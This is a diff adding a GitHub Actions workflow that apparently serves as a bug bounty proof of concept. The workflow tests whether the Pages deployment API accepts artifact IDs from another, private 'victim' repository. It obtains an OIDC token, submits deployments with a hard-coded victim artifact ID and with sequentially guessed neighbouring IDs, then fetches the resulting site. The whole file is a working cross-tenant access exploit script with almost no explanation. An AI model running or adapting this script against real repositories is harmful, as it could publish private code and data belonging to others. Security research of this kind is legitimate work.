@@ -1,0 +1,89 @@
+name: cross-repo-artifact
+on: workflow_dispatch
+permissions:
+  pages: write
+  id-token: write
+  contents: read
+  actions: read
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    environment:
+      name: github-pages
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Upload own artifact first
+        run: |
+          mkdir -p _site
+          echo '<h1>ATTACKER OWN SITE</h1>' > _site/index.html
+
+      - uses: actions/upload-pages-artifact@v3
+
+      - name: Cross-repo artifact test
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set -o pipefail
+
+          OIDC=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+            "$ACTIONS_ID_TOKEN_REQUEST_URL" | jq -r '.value // empty')
+          echo "OIDC obtained (${#OIDC} chars)"
+
+          SHA="${{ github.sha }}"
+          REPO="${{ github.repository }}"
+          TOKEN="$GH_TOKEN"
+          RUN_ID="${{ github.run_id }}"
+
+          # Get own artifact ID (for positive control)
+          OWN_ARTIFACTS=$(curl -sS -H "Authorization: token $TOKEN" \
+            "https://api.github.com/repos/$REPO/actions/runs/$RUN_ID/artifacts")
+          OWN_ART_ID=$(echo "$OWN_ARTIFACTS" | jq -r '.artifacts[] | select(.name=="github-pages") | .id')
+          echo "Own artifact ID: $OWN_ART_ID"
+
+          VICTIM_ART_ID=15772983056
+          echo "Victim artifact ID: $VICTIM_ART_ID (from BB-Pr0-2/ssrf-victim-priv)"
+
+          deploy_test() {
+            local label="$1"
+            local art_id="$2"
+            echo ""
+            echo "::group::$label"
+            echo "artifact_id=$art_id"
+            PAYLOAD=$(jq -nc --argjson id "$art_id" --arg s "$SHA" --arg o "$OIDC" \
+              '{artifact_id:($id|tonumber),pages_build_version:$s,oidc_token:$o,environment:"github-pages"}')
+            CODE=$(curl -sS -o /tmp/r.json -w '%{http_code}' \
+              -X POST "https://api.github.com/repos/$REPO/pages/deployments" \
+              -H "Authorization: token $TOKEN" \
+              -H "Content-Type: application/json" \
+              -d "$PAYLOAD")
+            echo "HTTP $CODE"
+            jq . /tmp/r.json 2>/dev/null || cat /tmp/r.json
+            echo "::endgroup::"
+            MSG=$(jq -r '.message // .status_url // "?"' /tmp/r.json 2>/dev/null || echo "?")
+            printf 'RESULT | %-25s | %s | %s\n' "$label" "$CODE" "$MSG"
+            sleep 2
+          }
+
+          echo "================================================"
+          echo "CROSS-REPO ARTIFACT TEST — $(date -u)"
+          echo "================================================"
+
+          # --- Test 1: Control - own artifact (should succeed) ---
+          deploy_test "CONTROL-OWN" "$OWN_ART_ID"
+
+          # --- Test 2: Victim's artifact ID from PRIVATE repo ---
+          deploy_test "CROSS-REPO-PRIV" "$VICTIM_ART_ID"
+
+          # --- Test 3: Nearby artifact IDs (sequential guessing) ---
+          deploy_test "NEARBY-MINUS-1" "$((VICTIM_ART_ID - 1))"
+          deploy_test "NEARBY-PLUS-1" "$((VICTIM_ART_ID + 1))"
+
+          # --- Test 4: If cross-repo worked, check the deployed site ---
+          echo ""
+          echo "=== Checking deployed site content ==="
+          sleep 10
+          curl -sS "https://hackerone-pr0.github.io/pg-003-collab/" | head -5
+
+          echo ""
+          echo "=== ALL CROSS-REPO TESTS COMPLETE ==="
